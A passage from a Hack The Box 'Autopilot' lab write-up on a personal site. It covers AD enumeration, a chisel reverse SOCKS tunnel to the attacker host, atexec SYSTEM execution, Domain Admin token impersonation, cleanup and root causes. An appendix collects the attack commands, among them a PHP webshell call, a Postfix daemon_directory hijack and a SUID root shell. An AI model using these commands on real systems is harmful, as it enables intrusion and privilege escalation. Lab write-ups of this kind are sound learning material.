+<span class="w">  </span>-D<span class="w"> </span><span class="s1">&#39;svc_ldap@autopilot.htb&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-w<span class="w"> </span><span class="s1">&#39;[REDACTED]&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-b<span class="w"> </span><span class="s1">&#39;DC=autopilot,DC=htb&#39;</span>
+</code></pre></div>
+
+<p>I also used Python <code>ldap3</code> scripts for targeted queries. The enumeration
+confirmed:</p>
+<ul>
+<li><code>sa-joshua.harris</code> was a member of <strong>System Administrators</strong> and
+  <strong>DnsAdmins</strong>.</li>
+<li><code>sa-joshua.harris</code> was <strong>not</strong> a local administrator on DC01 or WS02.</li>
+<li><code>stephanie.lewis</code> was a local administrator on <strong>WS02</strong>.</li>
+<li><code>da-stephanie.lewis</code> was a Domain Admin account.</li>
+<li>WS02 was at <code>172.16.20.15</code>; DC01 was at <code>172.16.20.1</code>.</li>
+</ul>
+<h3 id="52-adcs-enumeration">5.2 ADCS enumeration</h3>
+<p>AD Certificate Services was present. I ran <code>certipy</code> with the <code>svc_ldap</code>
+credentials:</p>
+<div class="highlight"><pre><span></span><code>certipy<span class="w"> </span>find<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-u<span class="w"> </span><span class="s1">&#39;svc_ldap@autopilot.htb&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-p<span class="w"> </span><span class="s1">&#39;[REDACTED]&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-dc-ip<span class="w"> </span><span class="m">172</span>.16.20.1<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-vulnerable
+</code></pre></div>
+
+<p>The CA <code>autopilot-DC01-CA</code> and the published templates were identified. The
+final path did not require a certificate attack, so this was left as an
+alternate route.</p>
+<h3 id="53-reverse-socks-tunnel-with-chisel">5.3 Reverse SOCKS tunnel with chisel</h3>
+<p>Direct access to <code>172.16.20.0/24</code> was not available from the attack host. I
+uploaded <code>chisel</code> to grommunio through the HTTP staging server and started a
+reverse SOCKS tunnel.</p>
+<p>On the attack host:</p>
+<div class="highlight"><pre><span></span><code>./chisel<span class="w"> </span>server<span class="w"> </span>--port<span class="w"> </span><span class="m">9002</span><span class="w"> </span>--reverse<span class="w"> </span>--verbose
+</code></pre></div>
+
+<p>On grommunio, from the root shell:</p>
+<div class="highlight"><pre><span></span><code>./chisel<span class="w"> </span>client<span class="w"> </span>--keepalive<span class="w"> </span>15s<span class="w"> </span><span class="m">10</span>.10.14.1:9002<span class="w"> </span>R:socks
+</code></pre></div>
+
+<p>The SOCKS5 proxy was then available locally at:</p>
+<div class="highlight"><pre><span></span><code>127.0.0.1:1080
+</code></pre></div>
+
+<p>The chisel client was run as root so it could reach the internal network and
+remain stable for the AD tooling.</p>
+<h3 id="54-socksconnectso-transparent-socks-for-impacket">5.4 <code>socksconnect.so</code> — transparent SOCKS for Impacket</h3>
+<p>Many AD tools do not natively support SOCKS5. I compiled a small <code>LD_PRELOAD</code>
+shim that intercepts <code>connect()</code> and redirects connections for internal
+addresses (<code>172.16.0.0/16</code> and <code>10.129.3.216</code>) through the SOCKS proxy.</p>
+<p>Compile:</p>
+<div class="highlight"><pre><span></span><code>gcc<span class="w"> </span>-shared<span class="w"> </span>-fPIC<span class="w"> </span>-o<span class="w"> </span>socksconnect.so<span class="w"> </span>socksconnect.c<span class="w"> </span>-ldl
+</code></pre></div>
+
+<p>Use:</p>
+<div class="highlight"><pre><span></span><code><span class="nb">export</span><span class="w"> </span><span class="nv">LD_PRELOAD</span><span class="o">=</span>/tmp/work/socksconnect.so
+</code></pre></div>
+
+<p>For HTTP services on grommunio's loopback (including the admin API), <code>curl</code>
+was pointed at the SOCKS proxy directly:</p>
+<div class="highlight"><pre><span></span><code>curl<span class="w"> </span>--socks5-hostname<span class="w"> </span><span class="m">127</span>.0.0.1:1080<span class="w"> </span>-k<span class="w"> </span>https://127.0.0.1:8443/api/v1/...
+</code></pre></div>
+
+<hr />
+<h2 id="6-ws02-system-and-domain-admin-token">6. WS02 — SYSTEM and Domain Admin token</h2>
+<h3 id="61-system-via-atexec">6.1 SYSTEM via <code>atexec</code></h3>
+<p><code>stephanie.lewis</code> was a local administrator on WS02. Impacket's <code>atexec.py</code>
+creates a scheduled task and runs the command as <code>SYSTEM</code>:</p>
+<div class="highlight"><pre><span></span><code><span class="nv">LD_PRELOAD</span><span class="o">=</span>/tmp/work/socksconnect.so<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>atexec.py<span class="w"> </span><span class="s1">&#39;autopilot.htb/stephanie.lewis:[REDACTED]@172.16.20.15&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s1">&#39;cmd.exe /c whoami&#39;</span>
+</code></pre></div>
+
+<p>Result:</p>
+<div class="highlight"><pre><span></span><code>nt authority\system
+</code></pre></div>
+
+<h3 id="62-finding-the-domain-admin-token">6.2 Finding the Domain Admin token</h3>
+<p>WS02 had an interactive session (session 1) with a PowerShell process running
+as the Domain Admin account <code>da-stephanie.lewis</code>. Process and session
+enumeration identified:</p>
+<div class="highlight"><pre><span></span><code>PID 5472 — powershell.exe — session 1 — AUTOPILOT\da-stephanie.lewis
+</code></pre></div>
+
+<p>A first attempt used <code>CreateProcessWithTokenW</code> to spawn a child process under
+the duplicated token. The children exited immediately, so I switched to
+in-process impersonation.</p>
+<h3 id="63-in-process-token-impersonation">6.3 In-process token impersonation</h3>
+<p><code>DaAction2.cs</code> performs the following:</p>
+<ol>
+<li><code>OpenProcess</code> on PID 5472.</li>
+<li><code>OpenProcessToken</code> with <code>TOKEN_DUPLICATE | TOKEN_QUERY | TOKEN_IMPERSONATE</code>.</li>
+<li><code>DuplicateTokenEx</code> with <code>SecurityImpersonation</code>.</li>
+<li><code>WindowsIdentity.Impersonate(...)</code>.</li>
+<li>Read the target file over SMB using the impersonated identity.</li>
+</ol>
+<p>The program was compiled on WS02 with <code>csc.exe</code> and executed:</p>
+<div class="highlight"><pre><span></span><code><span class="n">C</span><span class="p">:\</span><span class="n">Windows</span><span class="p">\</span><span class="n">Temp</span><span class="p">\</span><span class="n">DaAction2</span><span class="p">.</span><span class="n">exe</span> <span class="n">5472</span> <span class="n">smbread</span>
+</code></pre></div>
+
+<p>Output:</p>
+<div class="highlight"><pre><span></span><code>=== start 2026-10-23 06:26:23Z args=5472 smbread
+Impersonated: AUTOPILOT\da-stephanie.lewis IsSystem=False ImpLevel=Impersonation AuthType=Negotiate
+IsInRole(DA)=False IsInRole(EA)=False
+try \\172.16.20.1\C$\Users\Administrator\Desktop\root.txt
+  exists=True
+  CONTENT: HTB{root_flag_redacted}
+C$ entries=14 first=\\172.16.20.1\C$\$Recycle.Bin
+=== done
+</code></pre></div>
+
+<p>The <code>IsInRole(DA)=False</code> result is a token/group-evaluation quirk; the SMB
+access to <code>C$</code> and the successful read of the Administrator desktop prove the
+token had the necessary rights.</p>
+<h3 id="64-root-flag">6.4 Root flag</h3>
+<p>The root flag was read from:</p>
+<div class="highlight"><pre><span></span><code>\\172.16.20.1\C$\Users\Administrator\Desktop\root.txt
+</code></pre></div>
+
+<div class="highlight"><pre><span></span><code>HTB{root_flag_redacted}
+</code></pre></div>
+
+<hr />
+<h2 id="7-cleanup">7. Cleanup</h2>
+<p>The engagement was cleaned up after the flags were captured.</p>
+<h3 id="71-restoring-postfix">7.1 Restoring Postfix</h3>
+<p>The final root payload restored the packaged Postfix path and reloaded the
+service:</p>
+<div class="highlight"><pre><span></span><code>/usr/sbin/postconf<span class="w"> </span>-e<span class="w"> </span><span class="s1">&#39;daemon_directory=/usr/lib/postfix/bin&#39;</span>
+/usr/sbin/postfix<span class="w"> </span>reload
+</code></pre></div>
+
+<p><code>daemon_directory</code> was verified as <code>/usr/lib/postfix/bin</code>, <code>systemctl
+is-active postfix</code> returned <code>active</code>, and the SMTP banner began with <code>220</code>.</p>
+<p>The compiled default <code>/usr/libexec/postfix</code> and an earlier <code>/usr/lib/postfix/sbin</code>
+attempt did not match this host's package layout; <code>/usr/lib/postfix/bin</code> was the
+working directory.</p>
+<h3 id="72-removing-the-temporary-admin-role">7.2 Removing the temporary admin role</h3>
+<p>The temporary <code>ctfadmin</code> role and its relations were deleted directly from the
+grommunio database:</p>
+<div class="highlight"><pre><span></span><code><span class="k">DELETE</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">configs</span>
+<span class="k">WHERE</span><span class="w"> </span><span class="n">service</span><span class="o">=</span><span class="s1">&#39;postfix&#39;</span><span class="w"> </span><span class="k">AND</span><span class="w"> </span><span class="n">file</span><span class="o">=</span><span class="s1">&#39;main&#39;</span><span class="w"> </span><span class="k">AND</span><span class="w"> </span><span class="o">`</span><span class="k">key</span><span class="o">`=</span><span class="s1">&#39;daemon_directory&#39;</span><span class="p">;</span>
+
+<span class="k">DELETE</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">admin_role_permission_relation</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">role_id</span><span class="o">=</span><span class="mi">1</span><span class="p">;</span>
+<span class="k">DELETE</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">admin_user_role_relation</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">role_id</span><span class="o">=</span><span class="mi">1</span><span class="p">;</span>
+<span class="k">DELETE</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">admin_roles</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">id</span><span class="o">=</span><span class="mi">1</span><span class="p">;</span>
+</code></pre></div>
+
+<h3 id="73-removing-web-artifacts">7.3 Removing web artifacts</h3>
+<p>The cleanup removed:</p>
+<ul>
+<li>the <code>cmd.php</code> webshell and test PHP files</li>
+<li>the <code>pwn</code> directory and the uploaded <code>postfix-script</code></li>
+<li>the SUID <code>rootbash</code> copies in <code>/tmp</code>, <code>/var/tmp</code>, <code>/dev/shm</code>, and the Files
+  <code>pwn</code> directory</li>
+<li>the <code>files_versions</code> entries for the uploaded files</li>
+<li>temporary scripts and logs on grommunio</li>
+</ul>
+<h3 id="74-clearing-the-dns-plugin-value">7.4 Clearing the DNS plugin value</h3>
+<p>During an attempted <code>DnsAdmins</code> side path, the DNS
+<code>ServerLevelPluginDll</code> value had been set to a UNC path pointing at a listener
+on grommunio. The listener only observed the connection; no DLL was loaded.
+The value was cleared over Samba's DNS RPC interface using the
+<code>sa-joshua.harris</code> credentials:</p>
+<div class="highlight"><pre><span></span><code>python3<span class="w"> </span>dnsclear.py
+</code></pre></div>
+
+<p>The value was verified empty after the change.</p>
+<h3 id="75-shutting-down-the-tunnels">7.5 Shutting down the tunnels</h3>
+<ul>
+<li>The chisel client on grommunio was killed.</li>
+<li>The SMB listener on grommunio was killed.</li>
+<li>The local chisel server on port <code>9002</code> was stopped.</li>
+<li>The local HTTP staging server on port <code>8000</code> was stopped.</li>
+<li>No listeners remained on <code>1080</code>, <code>9002</code>, or <code>8000</code>.</li>
+</ul>
+<p>The target was intentionally left in a clean state and access was closed.</p>
+<hr />
+<h2 id="8-root-causes-and-takeaways">8. Root causes and takeaways</h2>
+<ol>
+<li>
+<p><strong>PHP execution in user-writable storage.</strong> The Files data directory was
+   writable via WebDAV and executable by the web server. A user-supplied <code>.php</code>
+   file therefore became remote code execution as <code>grofiles</code>.</p>
+</li>
+<li>
+<p><strong>Privileged Postfix configuration through the admin API.</strong> The
+   <code>grommunio-dbconf</code> commit hook runs <code>postconf</code> and <code>systemctl reload postfix</code>
+   with elevated privileges. Because <code>daemon_directory</code> could be pointed at a
+   writable directory, the reload executed an attacker-controlled
+   <code>postfix-script</code> as root.</p>
+</li>
+<li>
+<p><strong>Sensitive credentials in mail and session storage.</strong> The S/MIME mailbox
+   contained a service-admin password, and the grommunio web session store
+   contained reusable user passwords. Both were recoverable after host
+   compromise.</p>
+</li>
+<li>
+<p><strong>Over-privileged local administrator.</strong> <code>stephanie.lewis</code> was a local
+   administrator on WS02, which allowed <code>atexec.py</code> to run as SYSTEM.</p>
+</li>
+<li>
+<p><strong>Domain Admin token on a workstation.</strong> An interactive PowerShell process
+   on WS02 held a <code>da-stephanie.lewis</code> token. SYSTEM-level token duplication
+   and in-process impersonation converted that into domain-wide SMB access.</p>
+</li>
+<li>
+<p><strong>Service-account hygiene.</strong> <code>sa-joshua.harris</code> was in System Administrators
+   and DnsAdmins, and its password was sent by email. The account was not a
+   local admin on the target hosts, but its DNS rights enabled a separate
+   attack path.</p>
+</li>
+</ol>
+<hr />
+<h2 id="appendix-a-key-commands">Appendix A — Key commands</h2>
+<div class="highlight"><pre><span></span><code><span class="c1"># Web shell</span>
+curl<span class="w"> </span>-k<span class="w"> </span>--resolve<span class="w"> </span>grommunio.autopilot.htb:443:10.129.3.216<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s2">&quot;c=id&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>https://grommunio.autopilot.htb/files/data/deborah.hernandez/files/cmd.php
+
+<span class="c1"># Admin API login</span>
+curl<span class="w"> </span>-sk<span class="w"> </span>https://127.0.0.1:8443/api/v1/login<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;user=deborah.hernandez@autopilot.htb&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">&#39;pass=[REDACTED]&#39;</span>
+
+<span class="c1"># Redirect Postfix daemon_directory</span>
+curl<span class="w"> </span>-sk<span class="w"> </span>-X<span class="w"> </span>PUT<span class="w"> </span>https://127.0.0.1:8443/api/v1/system/dbconf/postfix/main/<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-H<span class="w"> </span><span class="s2">&quot;Cookie: grommunioAuthJwt=</span><span class="nv">$JWT</span><span class="s2">&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-H<span class="w"> </span><span class="s2">&quot;X-Csrf-Token: </span><span class="nv">$CSRF</span><span class="s2">&quot;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-H<span class="w"> </span><span class="s1">&#39;Content-Type: application/json&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-d<span class="w"> </span><span class="s1">&#39;{&quot;data&quot;:{&quot;daemon_directory&quot;:&quot;/var/lib/grommunio-files/data/deborah.hernandez/files/pwn&quot;}}&#39;</span>
+
+<span class="c1"># SUID root shell</span>
+/var/lib/grommunio-files/data/deborah.hernandez/files/pwn/rootbash<span class="w"> </span>-p<span class="w"> </span>-c<span class="w"> </span><span class="s1">&#39;id&#39;</span>
+
+<span class="c1"># chisel server (attacker)</span>
+./chisel<span class="w"> </span>server<span class="w"> </span>--port<span class="w"> </span><span class="m">9002</span><span class="w"> </span>--reverse<span class="w"> </span>--verbose
+
+<span class="c1"># chisel client (grommunio, root)</span>
+./chisel<span class="w"> </span>client<span class="w"> </span>--keepalive<span class="w"> </span>15s<span class="w"> </span><span class="m">10</span>.10.14.1:9002<span class="w"> </span>R:socks
+
+<span class="c1"># Impacket through SOCKS</span>
+<span class="nv">LD_PRELOAD</span><span class="o">=</span>/tmp/work/socksconnect.so<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>atexec.py<span class="w"> </span><span class="s1">&#39;autopilot.htb/stephanie.lewis:[REDACTED]@172.16.20.15&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span><span class="s1">&#39;cmd.exe /c whoami&#39;</span>
+
+<span class="c1"># DA token impersonation + SMB read</span>
+DaAction2.exe<span class="w"> </span><span class="m">5472</span><span class="w"> </span>smbread
+
+<span class="c1"># Restore Postfix</span>
+/usr/sbin/postconf<span class="w"> </span>-e<span class="w"> </span><span class="s1">&#39;daemon_directory=/usr/lib/postfix/bin&#39;</span>
+/usr/sbin/postfix<span class="w"> </span>reload
+</code></pre></div>
+
+<hr />
+<h2 id="appendix-b-recovered-credentials">Appendix B — Recovered credentials</h2>
+<div class="highlight"><pre><span></span><code>deborah.hernandez : [REDACTED]
+svc_ldap          : [REDACTED]
+svc_smime         : [REDACTED]
+stephanie.lewis   : [REDACTED]
+joshua.harris     : [REDACTED]
+sa-joshua.harris  : [REDACTED]
+mysql grommunio   : [REDACTED]
+S/MIME passphrase : [REDACTED]
+</code></pre></div>
+
+<hr />
+<h2 id="appendix-c-artifacts-used">Appendix C — Artifacts used</h2>
+<table>
+<thead>
+<tr>
+<th>Artifact</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>cmd.php</code></td>
+<td>PHP command shell in Deborah's Files directory</td>
+</tr>
+<tr>
+<td><code>rce.sh</code> / <code>runroot.sh</code></td>
+<td>Helpers to run commands and the SUID bash</td>
+</tr>
+<tr>
+<td><code>stage_payload.sh</code> / <code>stage_payload2.sh</code></td>
+<td>Postfix hijack payload (SUID bash, flag copy)</td>
+</tr>
+<tr>
+<td><code>trigger_privesc.sh</code></td>
+<td>Admin API <code>dbconf</code> trigger</td>
+</tr>
+<tr>
+<td><code>sessions_b64.txt</code></td>
+<td>Base64 grommunio web-session payloads</td>
+</tr>
+<tr>
+<td><code>dec.txt</code></td>
+<td>Decrypted S/MIME mail with <code>sa-joshua.harris</code> credentials</td>
+</tr>
+<tr>
+<td><code>logins.json</code> / <code>key4.db</code></td>
+<td>Thunderbird saved-login data</td>
+</tr>
+<tr>
+<td><code>socksconnect.c</code> / <code>socksconnect.so</code></td>
+<td>SOCKS5 <code>LD_PRELOAD</code> shim</td>
+</tr>
+<tr>
+<td><code>chisel_server.log</code></td>
+<td>Reverse SOCKS tunnel log</td>
+</tr>
+<tr>
+<td><code>DaAction2.cs</code></td>
+<td>In-process DA token impersonation and SMB read</td>
+</tr>
+<tr>
+<td><code>TokenThief.cs</code></td>
+<td>Token/process enumeration</td>
+</tr>
+<tr>
+<td><code>dnsclear.py</code></td>
+<td>DNS <code>ServerLevelPluginDll</code> cleanup</td>
+</tr>
+<tr>
+<td><code>postfix-script</code></td>
+<td>Final root cleanup/restore script</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<p><em>Writeup generated from the engagement notes and artifacts in <code>/tmp/work</code>.</em></p>
+
+                <div class="writeup-footer-nav">
+                    <span></span>
+                    
+                <a href="cohort.html" class="wp-nav-link next">
+                    <span class="wp-dir">next writeup &rarr;</span>
+                    <span class="wp-name">HTB — Cohort</span>
+                </a>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container footer-inner">
+            <div class="footer-left">
+                &copy; <span id="year">2026</span> <strong>Charnyl Adaro</strong> · built with intent, no frameworks.
+            </div>
+            <div class="footer-socials">
+                <a href="https://linkedin.com/in/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn"><i class="fab fa-linkedin"></i></a>
+                <a href="https://github.com/charnyladaro" target="_blank" rel="noopener noreferrer" aria-label="GitHub"><i class="fab fa-github"></i></a>
+                <a href="mailto:charnyladaro@gmail.com" aria-label="Email"><i class="fas fa-envelope"></i></a>
+            </div>
+        </div>
+    </footer>
+
+    <script src="../script.js"></script>
+</body>
+</html>
